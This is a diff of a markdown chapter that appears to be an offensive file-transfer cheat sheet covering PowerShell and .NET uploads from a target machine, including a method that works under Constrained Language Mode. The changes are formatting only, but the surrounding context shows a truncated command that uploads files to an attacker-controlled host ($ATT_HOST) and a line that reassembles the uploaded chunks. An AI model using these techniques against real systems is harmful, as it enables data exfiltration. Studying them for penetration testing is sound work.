@@ -22,7 +22,7 @@ This chapter covers cases where previously documented methods will not work. The
 
 ## `Invoke-RestMethod` - large file upload
 
-* **NOTES**:
+**NOTES**:
   * PowerShell cmdlet
     * aliases:
       * `irm`
@@ -30,7 +30,7 @@ This chapter covers cases where previously documented methods will not work. The
     * a locally DNS-resolvable hostname/FQDN
       * solved, by modifying the `hosts` file (requires local administrative privileges)
     * the IP address of the listening network interface (that is being accessed; requires local administrative privileges)
-      * **NOTE**: no real advantage is gained, since the client still must be executed with elevated privileges (i.e. only avoids writing to `hosts` file)
+      * no real advantage is gained, since the client still must be executed with elevated privileges (i.e. only avoids writing to `hosts` file)
   * works good/reliable
     * using `Credentials` parameter results with errors, when uploading larger files, as observed during testing
       * workaround - manually add HTTP `Authorization` request header
@@ -153,7 +153,7 @@ chunk_count=$(ls -1 CHUNK_* | grep "$LFILE" | wc -l); cat CHUNK_1_"$LFILE".zip >
 
 ## `Invoke-WebRequest` - large file upload
 
-* **NOTES**:
+**NOTES**:
   * PowerShell cmdlet
     * aliases:
       * `iwr`
@@ -163,7 +163,7 @@ chunk_count=$(ls -1 CHUNK_* | grep "$LFILE" | wc -l); cat CHUNK_1_"$LFILE".zip >
     * a locally DNS-resolvable hostname/FQDN
       * solved, by modifying the `hosts` file (requires local administrative privileges)
     * the IP address of the listening network interface (that is being accessed; requires local administrative privileges)
-      * **NOTE**: no real advantage is gained, since the client still must be executed with elevated privileges (i.e. only avoids writing to `hosts` file)
+      * no real advantage is gained, since the client still must be executed with elevated privileges (i.e. only avoids writing to `hosts` file)
   * works good/reliable
     * using `Credentials` parameter results with errors, when uploading larger files, as observed during testing
       * workaround - manually add HTTP `Authorization` request header
@@ -286,13 +286,13 @@ chunk_count=$(ls -1 CHUNK_* | grep "$LFILE" | wc -l); cat CHUNK_1_"$LFILE".zip >
 
 ## `System.Net.WebClient.UploadFile` - large file upload
 
-* **NOTES**:
+**NOTES**:
   * .NET class method
   * for X.509 certificate validation to work, its `Common Name` field must contain one of the following:
     * a locally DNS-resolvable hostname/FQDN
       * solved, by modifying the `hosts` file (requires local administrative privileges)
     * the IP address of the listening network interface (that is being accessed; requires local administrative privileges)
-      * **NOTE**: no real advantage is gained, since the client still must be executed with elevated privileges (i.e. only avoids writing to `hosts` file)
+      * no real advantage is gained, since the client still must be executed with elevated privileges (i.e. only avoids writing to `hosts` file)
   * works good/reliable
   * very fast (compared to `Invoke-RestMethod` and `Invoke-WebRequest`)
   * adjust values to target environment, as required (e.g. file chunk size)
@@ -413,7 +413,7 @@ chunk_count=$(ls -1 CHUNK_* | grep "$LFILE" | wc -l); cat CHUNK_1_"$LFILE".zip >
 
 ## `Invoke-RestMethod` - file upload with CLM
 
-* **NOTE**: works with CLM (Constrained Language Mode), in specific client configurations
+**NOTE**: works with CLM (Constrained Language Mode), in specific client configurations
   * simplified form of previously documented file transfer techniques (HTTP/cleartext only)
   * possible, when only [allowed types](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_language_modes#constrainedlanguage-mode) are used
 
@@ -473,7 +473,7 @@ echo '[*] STARTING FILE UPLOAD'; $curr_dir=$pwd; $ATT_URL="http://$ATT_HOST`:$AT
 
 ## `Invoke-WebRequest` - file upload with CLM
 
-* **NOTE**: works with CLM (Constrained Language Mode), in specific client configurations
+**NOTE**: works with CLM (Constrained Language Mode), in specific client configurations
   * simplified form of previously documented file transfer techniques (HTTP/cleartext only)
   * possible, when only [allowed types](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_language_modes#constrainedlanguage-mode) are used
 
